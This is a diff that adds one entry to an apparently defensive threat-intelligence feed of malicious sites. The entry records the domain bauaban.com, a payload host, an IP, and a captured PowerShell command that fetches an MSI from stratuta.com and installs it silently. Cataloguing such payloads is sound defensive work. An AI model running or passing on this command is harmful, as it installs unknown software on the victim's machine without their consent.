@@ -1426,5 +1426,24 @@
     ],
     "ReportId": "cmx5ylitv0aky0oml56q440ks",
     "ScannedAt": "2026-12-02T10:04:29.026000+00:00"
+  },
+  {
+    "UrlDomain": "bauaban.com",
+    "DeliveryUrl": [
+      "stratuta.com"
+    ],
+    "PayloadUrl": [
+      "https://stratuta.com/x"
+    ],
+    "IP": [
+      "2.57.137.2"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://stratuta[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://stratuta.com/x"
+    ],
+    "ReportId": "cmx634rz80and0omlx2a48cj6",
+    "ScannedAt": "2026-12-02T12:11:25.782000+00:00"
   }
 ]
